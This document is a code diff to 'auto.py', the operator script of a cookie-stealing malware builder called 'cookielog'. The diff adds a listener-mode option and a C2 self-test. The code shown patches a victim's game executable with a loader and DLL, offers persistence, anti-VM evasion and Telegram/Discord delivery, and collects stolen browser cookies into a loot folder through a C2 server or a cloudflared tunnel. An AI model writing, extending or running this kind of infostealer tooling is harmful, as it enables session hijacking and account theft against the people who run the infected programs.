@@ -25,6 +25,7 @@ Usage:
     python auto.py game.exe --no-anti-vm                    # disable VM detection (for testing in VMs)
     python auto.py game.exe --find-port                     # auto-scan for a free port (9400-9500)
     python auto.py game.exe --tunnel                        # C2 over a cloudflared quick tunnel (https)
+    python auto.py game.exe --listener auto|always|never   # local listener: automatic / forced / skipped
 
     python auto.py --config             # show saved settings (config.json)
     python auto.py --clear-telegram     # remove saved Telegram token
@@ -62,7 +63,8 @@ BIN    = os.path.join(HERE, "bin")
 from cklog.auto_config import (load_config, save_config, show_config, telegram_probe,
                          gate_telegram, tg_lookup_chatid)
 from cklog.auto_network import (detect_ip, _is_private_ip, detect_public_ip,
-                          find_best_port, check_c2_reachable, find_port_owner_pid)
+                          find_best_port, check_c2_reachable, find_port_owner_pid,
+                          selftest_c2)
 LOADER = os.path.join(BIN, "loader.exe")
 DLL    = os.path.join(BIN, "ckdll.dll")
 CKDEC  = os.path.join(BIN, "ckdec.exe")     # Embedded in loader.exe at build time
@@ -496,25 +498,6 @@ def start_tunnel(port):
     return url + "/"
 
 
-def check_c2_reachable(c2_url, timeout=4):
-    """Best-effort TCP connect to the C2 host:port. Honest about its limits:
-    from inside the LAN a failure can be a missing port-forward, a local
-    firewall, OR a failed NAT hairpin -- it cannot tell those apart. A success
-    only proves the port answers on this network path."""
-    try:
-        u = urllib.parse.urlparse(c2_url)
-        host = u.hostname
-        port = u.port or (443 if u.scheme == "https" else 80)
-        if host in ("127.0.0.1", "localhost"):
-            return True, "local"
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.settimeout(timeout)
-        s.connect((host, port))
-        s.close()
-        return True, "reachable"
-    except Exception as ex:
-        return False, str(ex)
-
 def wait_for_cookies(timeout=300):
     """Wait for loot/all_cookies.json to appear in loot/. Print summary when done."""
     json_path = os.path.join(LOOT, "all_cookies.json")
@@ -917,7 +900,7 @@ def interactive_loop():
 
         elif cmd == "gui":
             # Launch GUI picker, then run the full flow.
-            host_path, mode, gui_run, gui_tg, gui_dc, gui_persist, gui_c2, gui_avm, gui_tunnel = pick_gui()
+            host_path, mode, gui_run, gui_tg, gui_dc, gui_persist, gui_c2, gui_avm, gui_tunnel, gui_listener = pick_gui()
             if not host_path:
                 log("[-] nothing selected")
                 continue
@@ -941,7 +924,7 @@ def interactive_loop():
                     log("[-] refusing a loopback C2 for a remote victim: %s" % info["url"])
                     continue
             run_one(host_path, mode, gui_run, gui_port, telegram, discord,
-                    persist, gui_avm, gui_c2, gui_tunnel)
+                    persist, gui_avm, gui_c2, gui_tunnel, gui_listener)
 
         elif cmd == "infect":
             if not rest:
@@ -981,13 +964,14 @@ def interactive_loop():
                 cfg["persist"] = True
                 save_config(cfg)
 
-            run_one(host_path, mode, run_flag, port, telegram, discord, persist_flag)
+            run_one(host_path, mode, run_flag, port, telegram, discord, persist_flag,
+                    listener_mode=listener_mode)
 
         else:
             log("invalid command: '%s' -- type 'help' for command list" % cmd)
 
 
-def run_one(host_path, mode, run_local, port, telegram, discord, persist, no_anti_vm=False, c2_override=None, tunnel=False):
+def run_one(host_path, mode, run_local, port, telegram, discord, persist, no_anti_vm=False, c2_override=None, tunnel=False, listener_mode="auto"):
     """Execute the full infect flow for a single target."""
     log("=" * 60)
     log("  cookielog -- infecting %s" % os.path.basename(host_path))
@@ -1038,8 +1022,12 @@ def run_one(host_path, mode, run_local, port, telegram, discord, persist, no_ant
     # A manually supplied remote endpoint is already served elsewhere. A quick
     # tunnel instead needs a loopback listener behind cloudflared.
     remote_c2 = bool(c2_override) and _remote_c2(c2_url, run_local) and not tunnel
-    if remote_c2:
-        log("\n[3/5] listener: remote C2, local listener not started")
+    start_here = (listener_mode == "always" or
+                  (listener_mode == "auto" and not remote_c2))
+    if listener_mode == "never" and tunnel:
+        log("[!] listener=never with --tunnel: the tunnel has no local endpoint")
+    if not start_here:
+        log("\n[3/5] listener: skipped (listener=%s)" % listener_mode)
         listener = None
     else:
         log("\n[3/5] starting listener...")
@@ -1111,8 +1099,11 @@ def run_one(host_path, mode, run_local, port, telegram, discord, persist, no_ant
                     log("[+] original .exe restored after error")
 
     # 6. Wait for cookies
-    if remote_c2:
-        log("[*] staged for %s; loot lands on the C2 host (rsync from there)" % c2_url)
+    if listener is None:
+        if remote_c2:
+            log("[*] staged for %s; loot lands on the C2 host (rsync from there)" % c2_url)
+        else:
+            log("[*] listener skipped; waiting is up to the external C2 host")
         return
     try:
         wait_for_cookies(timeout=300)
@@ -1163,6 +1154,8 @@ def main():
     no_anti_vm = False
     find_port = False
     tunnel = False
+    selftest = False
+    listener_mode = "auto"
 
     # Parse args
     args = sys.argv[1:]
@@ -1195,6 +1188,13 @@ def main():
             clear_tg = True; i += 1
         elif a == "--clear-discord":
             clear_dc = True; i += 1
+        elif a == "--listener" and i + 1 < len(args):
+            listener_mode = args[i + 1]; i += 2
+            if listener_mode not in ("auto", "always", "never"):
+                log("[-] invalid --listener value: %s (auto|always|never)" % listener_mode)
+                return 2
+        elif a == "--selftest":
+            selftest = True; i += 1
         elif not a.startswith("--"):
             # Join remaining non-flag args as the host path (handles spaces).
             parts = []
@@ -1208,6 +1208,12 @@ def main():
     if show_cfg:
         show_config()
         return 0
+
+    # --selftest: prove the listener -> POST -> disk path and exit
+    if selftest:
+        ok, detail = selftest_c2()
+        log(("[+] selftest PASS: %s" if ok else "[-] selftest FAIL: %s") % detail)
+        return 0 if ok else 1
 
     # --clear-telegram / --clear-discord: remove from config and exit
     if clear_tg or clear_dc:
@@ -1351,7 +1357,8 @@ def main():
             return 1
         log("[+] target (%s): %s" % (mode, host_path))
     else:
-        host_path, mode, gui_run, gui_tg, gui_dc, gui_persist, gui_c2, gui_avm, gui_tunnel = pick_gui(tunnel)
+        host_path, mode, gui_run, gui_tg, gui_dc, gui_persist, gui_c2, gui_avm, gui_tunnel, gui_listener = pick_gui(tunnel)
+        listener_mode = gui_listener
         if not host_path:
             log("[-] nothing selected")
             return 1
@@ -1415,8 +1422,12 @@ def main():
     # 4. A manually supplied remote endpoint is already served elsewhere;
     #    --tunnel needs a loopback listener behind cloudflared.
     remote_c2 = bool(c2_override) and _remote_c2(c2_url, run_local) and not tunnel
-    if remote_c2:
-        log("\n[4/5] listener: remote C2, local listener not started")
+    start_here = (listener_mode == "always" or
+                  (listener_mode == "auto" and not remote_c2))
+    if listener_mode == "never" and tunnel:
+        log("[!] listener=never with --tunnel: the tunnel has no local endpoint")
+    if not start_here:
+        log("\n[4/5] listener: skipped (listener=%s)" % listener_mode)
         listener = None
     else:
         log("\n[4/5] starting listener...")
@@ -1516,8 +1527,11 @@ def main():
                     log("[+] original .exe restored after error")
 
     # 7. Wait for cookies
-    if remote_c2:
-        log("[*] staged for %s; loot lands on the C2 host (rsync from there)" % c2_url)
+    if listener is None:
+        if remote_c2:
+            log("[*] staged for %s; loot lands on the C2 host (rsync from there)" % c2_url)
+        else:
+            log("[*] listener skipped; waiting is up to the external C2 host")
         return 0
     try:
         wait_for_cookies(timeout=300)
